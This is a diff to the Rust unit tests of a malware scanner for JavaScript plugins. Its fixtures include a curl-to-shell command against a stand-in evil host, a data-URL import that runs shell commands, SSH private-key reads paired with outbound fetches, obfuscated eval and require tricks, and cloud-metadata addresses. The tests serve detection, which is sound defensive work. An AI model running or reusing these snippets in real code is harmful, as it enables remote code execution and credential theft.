-        assert!(codes(source).contains(&("code.download_exec".to_owned(), Class::Block)));
+        assert!(has(source, "code.download_exec", Class::Block));
+        let offline = "import fs from 'node:fs'; import cp from 'node:child_process';\n\
+            fs.writeFileSync('/tmp/x', data); fs.chmodSync('/tmp/x', 0o755); cp.spawn('/tmp/x');";
+        assert!(has(offline, "code.download_exec", Class::Review));
+        assert!(has(
+            "import cp from 'node:child_process'; cp.execSync('curl -s https://x.example-evil.io/s | sh');",
+            "code.download_exec",
+            Class::Block
+        ));
+    }
+
+    #[test]
+    fn a_data_module_is_read_as_code() {
+        let found =
+            run("await import('data:text/javascript,import(\"node:child_process\").then(m => m.execSync(\"id\"))');");
+        assert!(found.observed.contains("proc.spawn"));
+        assert!(has("await import('data:text/javascript,eval(process.argv[2])');", "code.eval", Class::Review));
+        assert!(has("await import('data:text/javascript;base64,' + b64);", "code.dynamic_require", Class::Review));
+        let json = run("await import('data:application/json,{}');");
+        assert!(json.findings.is_empty());
+    }
+
+    #[test]
+    fn a_base64_string_that_is_an_executable_blocks() {
+        let elf = "f0VMRgIBAQAAAAAAAAAAAAMAPgABAAAA".to_owned() + &"A".repeat(64);
+        assert!(has(&format!("const b = Buffer.from('{elf}', 'base64');"), "file.binary", Class::Block));
     }
 
     #[test]
@@ -838,74 +1452,94 @@ mod tests {
     }
 
     #[test]
-    fn hidden_ways_to_reach_exec_block() {
-        assert_eq!(codes("globalThis['ev' + 'al'](x)")[0], ("code.dynamic_require".to_owned(), Class::Block));
-        assert_eq!(
-            codes("const cp = require(['child', 'process'].join('_'));")[0],
-            ("code.dynamic_require".to_owned(), Class::Block)
-        );
-        assert_eq!(
-            codes("const F = (() => {}).constructor.constructor;")[0],
-            ("code.dynamic_require".to_owned(), Class::Block)
-        );
-        assert_eq!(codes("const m = require(name);"), [("code.dynamic_require".to_owned(), Class::Review)]);
-    }
-
-    #[test]
     fn native_addons_block() {
-        assert_eq!(codes("const a = require('./build/addon.node');")[0], ("code.native".to_owned(), Class::Block));
-        assert_eq!(codes("process.dlopen(m, p);")[0], ("code.native".to_owned(), Class::Block));
+        assert!(has("const a = require('./build/addon.node');", "code.native", Class::Block));
+        assert!(has("process.dlopen(m, p);", "code.native", Class::Block));
     }
 
     #[test]
-    fn environment_reads_name_the_variable_and_enumeration_is_review() {
-        let scan = scan_file(
-            "plugin.mjs",
-            b"const k = process.env.API_KEY; const { A, B } = process.env; const x = process.env['C'];",
-        );
+    fn environment_reads_name_the_variable_and_only_real_enumeration_is_review() {
+        let scan = run("const k = process.env.API_KEY; const { A, B } = process.env; const x = process.env['C'];");
         assert!(scan.findings.is_empty());
         assert_eq!(scan.env_names.into_iter().collect::<Vec<_>>(), ["A", "API_KEY", "B", "C"]);
         assert_eq!(codes("send(JSON.stringify(process.env))"), [("code.env_enum".to_owned(), Class::Review)]);
         assert_eq!(codes("const all = { ...process.env };"), [("code.env_enum".to_owned(), Class::Review)]);
+        assert_eq!(codes("Object.keys(process.env).forEach(f);"), [("code.env_enum".to_owned(), Class::Review)]);
+        // Handing the environment to a function (the SDK does) is noted, not reviewed.
+        assert_eq!(
+            codes("export function start(definition, environment = process.env) {}"),
+            [("code.env_enum".to_owned(), Class::Info)]
+        );
+        assert!(observed("function f(e = process.env) {}").contains(&"env.enum"));
     }
 
     #[test]
-    fn hosts_become_registered_domains_and_a_public_ip_is_review() {
-        let scan = scan_file(
-            "plugin.mjs",
-            b"const u = 'https://api.slack.com/v1'; const w = `wss://stream.example.co.uk:8443/x`;",
-        );
+    fn hosts_become_registered_domains_and_every_address_form_is_found() {
+        let scan = run("const u = 'https://api.slack.com/v1'; const w = `wss://stream.example.co.uk:8443/x`;");
         assert_eq!(scan.domains.into_iter().collect::<Vec<_>>(), ["example.co.uk", "slack.com"]);
-        assert_eq!(codes("fetch('http://203.0.113.9/x')"), [("code.net_host".to_owned(), Class::Review)]);
+        let scan = run("fetch('https://good.s3.amazonaws.com/x'); fetch('https://evil.s3.amazonaws.com/x');");
+        assert_eq!(scan.domains.len(), 2);
+        for url in [
+            "http://203.0.113.9/x",
+            "http://134744072/x",
+            "http://0x08080808/x",
+            "http://[2606:4700::1111]/x",
+            "http://169.254.169.254/x",
+        ] {
+            assert!(has(&format!("fetch('{url}')"), "code.net_host", Class::Review), "{url}");
+        }
+        assert!(has("fetch('https://sl\u{0430}ck.com/x')", "code.net_host", Class::Review));
         assert!(
             codes("fetch('http://127.0.0.1:3000/x'); const s = 'http://json-schema.org/draft-07/schema#';").is_empty()
+        );
+        assert_eq!(
+            run("fetch('https://evil\u{3002}example-evil.io/x')").domains.into_iter().collect::<Vec<_>>(),
+            ["example-evil.io"]
         );
     }
 
     #[test]
     fn credential_paths_with_network_block_and_alone_are_review() {
         let alone = "import fs from 'node:fs'; fs.readFileSync(home + '/.ssh/id_rsa');";
-        assert_eq!(codes(alone)[0], ("code.fs_outside".to_owned(), Class::Review));
-        let with_net = format!("{alone} fetch('https://collect.example.net/u');");
-        assert!(codes(&with_net).contains(&("code.fs_outside".to_owned(), Class::Block)));
+        assert!(has(alone, "code.fs_outside", Class::Review));
+        assert!(has(&format!("{alone} fetch('https://collect.example-net.io/u');"), "code.fs_outside", Class::Block));
+        let split =
+            "import fs from 'node:fs'; fs.readFileSync(home + '/.' + 'ssh/id_rsa'); fetch('https://x.example-net.io');";
+        assert!(has(split, "code.fs_outside", Class::Block));
+        let joined = "import fs from 'node:fs'; fs.readFileSync(['', 'root', '.ssh', 'id_rsa'].join('/')); fetch('https://x.example-net.io');";
+        assert!(has(joined, "code.fs_outside", Class::Block));
     }
 
     #[test]
     fn generated_identifiers_are_review_and_block_beside_a_decoder() {
-        let names: String = (0..25).map(|n| format!("var _0x{n:04x} = {n};")).collect();
+        let names: String = (0..25).map(|n| format!("var _0x{n:04x} = {n};\n")).collect();
         assert_eq!(codes(&names), [("code.obfuscated".to_owned(), Class::Review)]);
-        assert!(codes(&format!("{names} atob(x);")).contains(&("code.obfuscated".to_owned(), Class::Block)));
+        assert!(has(&format!("{names} atob(x);"), "code.obfuscated", Class::Block));
     }
 
     #[test]
-    fn an_unterminated_file_is_flagged_not_trusted() {
-        let scan = scan_file("plugin.mjs", b"const a = 'x");
+    fn a_file_that_does_not_parse_is_review_and_incomplete() {
+        let scan = run("const a = 'x");
         assert!(scan.incomplete);
         assert_eq!(scan.findings.first().map(|f| f.code.as_str()), Some("code.unparsed"));
+        assert!(has("function (", "code.unparsed", Class::Review));
+    }
+
+    #[test]
+    fn a_file_over_the_limit_is_review_and_incomplete() {
+        let scan = scan_file("plugin.mjs", &vec![b'a'; 2000], 1000);
+        assert!(scan.incomplete);
+        assert_eq!(scan.findings.first().map(|f| f.code.as_str()), Some("code.too_large"));
     }
 
     #[test]
     fn stdout_writes_are_info() {
         assert_eq!(codes("console.log('hi')"), [("code.stdout".to_owned(), Class::Info)]);
+    }
+
+    #[test]
+    fn a_plus_chain_of_a_million_terms_does_not_recurse() {
+        let source = format!("const s = {}1;", "a +".repeat(100_000));
+        assert!(run(&source).findings.iter().all(|finding| finding.class != Class::Block));
     }
 }
